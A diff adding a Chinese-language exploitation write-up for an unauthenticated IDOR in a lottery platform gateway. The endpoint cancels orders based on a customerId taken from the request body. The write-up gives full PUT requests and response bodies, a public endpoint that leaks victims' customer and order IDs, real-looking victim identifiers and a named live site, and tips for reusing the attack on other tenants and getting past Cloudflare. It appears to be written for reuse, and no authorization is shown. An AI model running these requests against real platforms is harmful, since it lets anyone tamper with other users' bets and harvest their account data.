@@ -1,0 +1,189 @@
+# LGS /lgw/internal/orders/cancel：订单归属授权基准 = 请求体自述 customerId（零凭据 IDOR）
+
+## 适用面
+- 目标：**TCG LGS 网关的 /lgw**（Jersey 1.18），全路径 `/lotto/lgw/internal/orders/cancel`。
+- 已在三个同族租户实例（不同 Merchant 头、不同运营方）上复现 ⇒ 属该产品线通用缺陷，不是单站配置问题。换站时只需把 `Merchant` 换成该站前端 JS 里硬编码的值。
+- 前置：**零账号零会话** —— 不带 `Authorization`、不带 Cookie，只需公开租户头 `Merchant: <merchant>` + `Device: PC|web` + `Content-Type: application/json`（`Language` 可选）。
+- 受害者身份与真实订单号来自**零凭据公开读面**：`GET /lgw/v2/orders/merchant/winning/recent?seconds_ago=86400`（含 `customerId` / `orderDetailId` / `orderContentId` / `orderNum` / `betAmount` / `winAmount` / `gameCode`），无需任何账号。
+- 环境：执行机必须绕代理（`curl --noproxy '*'` / requests `trust_env=False`）并强制 IPv4，否则常得 000/TLS EOF 假阴性；串行间隔 ≥1.4s。
+
+## 判据与证伪条件
+- 判据**不是** HTTP 状态码，而是 `errorCode` 档位（本族用 HTTP 500 表达业务语义）。
+- 「归属过滤器读请求体」最小判据：给出 `customerId` 与省掉 `customerId` 的错误码必须不同（两态可分），且 message 逐字回显请求体里的 customerId。
+- 「订单真实存在但归属由调用方决定」判据：他人真实 `orderDetailId` + 他人真实 `customerId` → `ORDER_NOT_DRAWABLE`（**不是** `ORDERS_NOT_FOUND`）；同一 orderId 只把 cid 改成 -1 → `LGS_ORDER_NOT_BELONG_TO_THE_SAME_CUSTOMER`。
+- 证伪：若同一 URL 在「带完整 Authorization 的合法会话」与「零凭据」下返回不同档位（例如零凭据落 401/0B），或省掉 customerId 后错误码与给出时完全相同而无法分叉，则本判定为错。
+
+## 实例 A：五发定性矩阵（全程无 Authorization）
+
+### W1 空操作基线（零副作用）
+```
+PUT /lotto/lgw/internal/orders/cancel HTTP/1.1
+Host: <target>
+Merchant: <merchant>
+Device: PC
+Content-Type: application/json
+
+{"customerId":-1,"orders":[]}
+```
+→ `HTTP 200`，4B，body=`true`（端点真实挂载、可执行，空数组即 no-op）
+
+### W2 「订单不存在」档
+```
+{"customerId":-1,"orders":[888888888888888888]}
+```
+→ `HTTP 500`，105B
+```json
+{"success":false,"errorCode":"ORDERS_NOT_FOUND","message":"Orders not found belong to the customer : -1"}
+```
+注意：message 里回显了请求体里的 customerId ⇒ 归属过滤器读的正是这个字段。
+
+### W3 路径对照（证明 /lotto 前缀必需）
+```
+PUT /lgw/internal/orders/cancel  {"customerId":-1,"orders":[]}
+```
+→ `HTTP 404`，564B nginx 默认 404 页 ⇒ 前缀写错不是鉴权结论。
+
+### W4 核心证据：他人真实订单 + 他人真实 cid
+```
+{"customerId":258731539,"orders":[1761960313]}
+```
+→ `HTTP 500`，83B
+```json
+{"success":false,"errorCode":"ORDER_NOT_DRAWABLE","message":"Order isn't drawable"}
+```
+判读：**不是** W2 的 `ORDERS_NOT_FOUND` ⇒ 服务端按 orderDetailId 真实查到了这条他人订单并组装了对象，且请求体自述的 `customerId=258731539` 通过了归属等值校验，请求前移到订单业务状态层。
+
+### W5 单变量对照（决定性）
+```
+{"customerId":-1,"orders":[1761960313]}
+```
+→ `HTTP 500`，132B
+```json
+{"success":false,"errorCode":"LGS_ORDER_NOT_BELONG_TO_THE_SAME_CUSTOMER","message":"The orders are not belong to the customer : -1"}
+```
+W4→W5 只改 `customerId` 一个变量，错误码就从 `ORDER_NOT_DRAWABLE` 翻为归属不匹配 ⇒ **授权基准完全由调用方提供**，服务端不校验调用方身份，只做「body.customerId == 订单真实归属」的等值比对。
+
+同时证伪「把 cid 改成 -1/自有号即可撤他人单、退款入指定账户」的调账机理：cid 必须等于真实归属才能过归属层，无法指定任意入账账户。
+
+## 实例 B：换租户同构复现（空体建形 + 缺键两态 + 前置读面 + 契约旁证）
+同一端点在另一运营方站点零凭据复现。该部署的基线形态与实例 A 不同（用「空体」而非「空数组」建形），所以**两种基线都要跑**，不要因为一种落 500 就判端点不存在。
+
+### B1 空体 → 进入 Jackson 绑定层（证明 handler 真实挂载，非 401/非未映射）
+```
+PUT /lotto/lgw/internal/orders/cancel HTTP/1.1
+Host: <target>
+Merchant: <merchant>
+Language: EN
+Device: web
+Content-Type: application/json
+
+(空体)
+```
+→ `HTTP 500`，105B
+```json
+{"success":false,"errorCode":"UNKNOWN_ERROR","message":"No content to map to Object due to end of input"}
+```
+判读：零凭据请求被受理并进入 JSON 绑定阶段。**空体 500 ≠ 端点不存在**。
+
+### B2 归属层决定性证据（回显请求体 customerId）
+```
+{"customerId":1,"orders":[999999999]}
+```
+→ `HTTP 500`，104B
+```json
+{"success":false,"errorCode":"ORDERS_NOT_FOUND","message":"Orders not found belong to the customer : 1"}
+```
+判读：零凭据进入业务层（非 401、非 0B、非 "null for uri"），message 逐字回显【请求体】customerId ⇒ 归属过滤器读的是 body 而非会话。
+
+### B3 缺键两态（身份确由请求体提供）
+```
+{"orders":[999999999]}
+```
+→ `HTTP 500`，45B `{"success":false,"errorCode":"UNKNOWN_ERROR"}`
+判读：去掉 `customerId` 后错误码与 B2 不同 ⇒ `customerId` 是绑定必填键且两态可分，身份来源是请求体。
+
+### B4 前置数据零凭据可得
+```
+GET /lgw/v2/orders/merchant/winning/recent?seconds_ago=86400
+```
+→ `HTTP 200`，753B
+```json
+[{"orderDetailId":1762156203,"orderContentId":3673847828,"customerId":276721122,"customerName":"...","orderNum":"FF15069186AIOK82E","betAmount":607,"winAmount":5948.6,"gameCode":"TCGFFC"}, ...]
+```
+（`/lotto/lgw/v2/...` 同结果）⇒ 他人身份 + 真实订单标识无需任何账号即可取得，为撤单原语提供前置数据。
+
+### B5 契约层 / 构建面旁证（零凭据只读，说明 /internal 非前端遗留而是真实映射）
+```
+GET /lotto/lgw/application.wadl   → HTTP 200，99497B（Jersey WADL）
+GET /lotto/lgw/jenkinsVersion     → HTTP 200，174B（无 Merchant、无 Authorization）
+```
+- WADL 解析出 210 个方法，`/internal` 子树含：`PUT /internal/orders/cancel`（id=cancelOrders）、`GET /internal/system/game_group/elott/{merchant}`、`POST /internal/launch_game`、`GET /internal/draw/latest`、`/internal/draw/history/...`；base 泄露内部主机名。method **无 request 参数声明** ⇒ Jackson 直接绑定 JSON 体（与 B1 现象一致）。
+- jenkinsVersion 回显构建指纹（Branch Name / Git Hash / System Name=tcg-lgw / build / build-time），可作同族站点批量识别与版本对比锚点。
+
+## 实例 C：https://www.s198.pw（第三租户实例，Cloudflare 前置 HTTP/2，2026-11-09）
+
+本实例的增量有两点：① 用 Jackson `FAIL_ON_UNKNOWN_PROPERTIES` 把 DTO **字段闭包**证明到位（不是「已知有两个字段」，而是「不存在任何隐藏鉴权/租户字段」）；② 用同后端相邻资源做「被正确实现」的对照，排除「这是设计如此」。
+
+### C1 前缀差异：缺口在 nginx，应用层无鉴权
+```
+PUT /lgw/internal/orders/cancel        body={}  → 404 / 564B nginx 默认 404 页
+PUT /lotto/lgw/internal/orders/cancel  body={}  → 500 / 45B {"success":false,"errorCode":"UNKNOWN_ERROR"}
+```
+唯一变量是 `/lotto` 别名前缀 ⇒ 与 finding 160 同根因（nginx location 缺 internal 白名单），应用层自身没有会话/鉴权拦截。
+
+### C2 DTO 字段闭包（零凭据，Jackson 三态法）
+| 请求体 | 响应 |
+|---|---|
+| `{"customerId":{"x":1}}` | 400/298B `Can not deserialize instance of java.lang.Integer out of START_OBJECT token … CancelOrderReq["customerId"]` |
+| `{"orders":{"x":1}}` | 400/296B `… java.util.ArrayList … CancelOrderReq["orders"]` |
+| `[]` | 400/238B `Can not deserialize instance of com.tcg.gateway.to.request.CancelOrderReq out of START_ARRAY token` |
+| `{"orders":[[]]}` | 400/291B `… java.lang.Long out of START_ARRAY … CancelOrderReq["orders"]` |
+| `{"zzzzNotAField":{"x":1}}` | 400/336B `Unrecognized field "zzzzNotAField" (Class …CancelOrderReq), not marked as ignorable` |
+
+⇒ 契约 = `com.tcg.gateway.to.request.CancelOrderReq { customerId: Integer, orders: ArrayList<Long> }`。
+该类开启 `FAIL_ON_UNKNOWN_PROPERTIES` ⇒ 逐个试 13 个候选字段（orderIds / subOrderIds / id / orderId / reason / status / type / orderType / merchant / token / cancelType / customerName / source …）全部 `Unrecognized` ⇒ **类中只有这 2 个字段，不存在隐藏鉴权/租户字段**。这是比「两态可分」更强的闭包证明，推荐在其它 DTO 上用同一手法。
+
+### C3 customerId 逐字回显（零凭据，自带归属证据）
+| 请求体（全部无 Authorization） | 响应 |
+|---|---|
+| `{"customerId":358787752,"orders":[999999999999]}` | 500/112B `ORDERS_NOT_FOUND` … `belong to the customer : 358787752` |
+| `{"customerId":999999999,"orders":[999999999999]}` | 500/112B … `: 999999999` |
+| `{"customerId":0,…}` / `-1` / `2147483647` | 500/104B / 105B / 113B，message 逐字回显 |
+| `{"customerId":358787752,"orders":[]}`（连打 3 次） | 200/4B `true`（sha 逐字节相同） |
+| `{"customerId":-1,"orders":[]}` | 200/4B `true` |
+| `{"orders":[]}` 或 `{}` | 500/45B `UNKNOWN_ERROR`（customerId 必填，缺则短路） |
+
+### C4 对照：同一能力在 `/lgw/orders/suborders/cancel` 上实现正确（排除「这是设计」）
+- 零凭据 4 档（`{}` / `{"customerId":{}}` / `{"orders":{}}` / `[]`）→ 一律 **HTTP 401 / content-length: 0 / 无 body / 无 x-error-code**（会话过滤器先于 Jackson 绑定）。
+- 带自有账号 token 后才进绑定层：`{}` → 400/217B `Can not deserialize instance of java.util.ArrayList …`（顶层是裸数组，DTO 里**没有** customerId）。
+- `[999999999999]` → 500/112B `Orders not found belong to the customer : <会话内 customerId>` ⇒ 归属取自**会话**，请求体无法改变。
+⇒ 同后端相邻资源做对了（会话派生归属 + DTO 不含 customerId），`internal/orders/cancel` 两者皆无 ⇒ **实现缺陷，不是设计**。
+
+### C5 影响边界与零资金变动旁证
+- 未证明撤掉一张真实他人注单：自建号无在途注单（LGW 订单读面需先 POST /lgw/sessions 建 LGW 会话，本号从未下注），按「只用不存在单号或自有无副作用单号」的纪律未做跨账号实弹；撤单是否触发退款入账同样未验证（属未探明，非阴性）。
+- 全程回读 `GET /wps/v2/wallets/balance` → main=0/sum=0/cur=0，sha 恒 658b20e408d4780b（与基线逐字节一致）；`GET /lotto/lgw/accounts/?prizeMode=Elott` → 200/69B `{"activeFlag":1,"balance":0,"availBalance":0}`。
+
+### C6 本实例失败原因追加
+9. **Cloudflare 前置**：必须 `--noproxy '*' -4 -k --path-as-is`；串行 4.5s+/请求，否则会被 CF 挑战或得假阴性。
+10. **只跑 `{}` 空体**：本实例空体落 500 UNKNOWN_ERROR（不是「端点不存在」），必须再跑空数组 `{"customerId":-1,"orders":[]}` 拿 200/`true` 基线。
+
+## 实际影响判读
+- **未发生任何状态变更**（三实例均如此）：实例 A 写前/写后 `GET /lgw/v2/orders/merchant/winning/recent?seconds_ago=86400` 两次 200/1920B、sha256 逐字节相同、目标 `orderDetailId=1761960313` 仍在榜。
+- 卡点一致：零凭据读面只吐**已开奖单**（非 `drawable`），缺少一个他人 `drawable` 状态的 `orderDetailId`，因此撤单未真实执行。
+- 一旦拿到他人 drawable 单号，按 W4/W5 单变量对照即可把 errorCode 从 `ORDER_NOT_DRAWABLE` 翻为 `LGS_ORDER_NOT_BELONG_THE_SAME_CUSTOMER`，完成「他人单被前移到业务状态层」的完整证明。
+- 定级：完整可复现的**访问控制缺陷**（零凭据 + 写方法 + 授权基准由可控数据决定 + 前置信息零凭据可得 + 内部面整体未隔离），按链完整度取 high；因无资金影响实测，不取 critical。
+
+## 失败时的常见原因
+1. **只打 `/lgw/internal/orders/cancel`**（丢 `/lotto` 前缀）→ nginx 404/564B。
+2. **加了 Authorization** 反而可能进另一条会话校验分支；本条的核心是零凭据。
+3. **用裸 orderId 数组** → Jackson 绑定失败，拿不到归属层语义，别误判为「不存在该字段」。
+4. **拿不到他人真实 orderDetailId** → 先跑公开读面 `winning/recent`；若该站无此读面，本条无法建立「订单被真实查到」的判据。
+5. **把 W2/B2 的 ORDERS_NOT_FOUND 当成授权已生效** → 注意它回显 request customerId，说明过滤器读的是请求体而非会话。
+6. **看到 500 就当失败** → 本族以 HTTP 500 + 具体 errorCode 表达业务语义，判据是 errorCode 档位，不是 HTTP 状态码。
+7. **只跑空数组基线** → 部分部署对空体返回 500 UNKNOWN_ERROR，要两种基线都跑再下结论。
+8. **忘了 `?_=` 缓存击穿**：串行复读同一 GET 时逐发加唯一查询串，避免代理/CDN 缓存造成「写后未变」的假结论。
+9. **Cloudflare 前置的站点**：必须 `--noproxy '*' -4 -k --path-as-is`，串行 ≥4.5s，否则被挑战得假阴性。
+10. **只做「两态可分」就收工** → 若该类开了 FAIL_ON_UNKNOWN_PROPERTIES，用「真实存在的键 + 非法类型」逐字段试一遍，可把 DTO 闭包钉死，结论强度大幅提升。
+
+## 纪律
+- 只做 no-op / 不存在 id / 他人真实 id 三档推进；一旦某档进入真正状态变更（出现 orderMasterId、榜单条目消失、余额变动），立即停止并复核回滚。
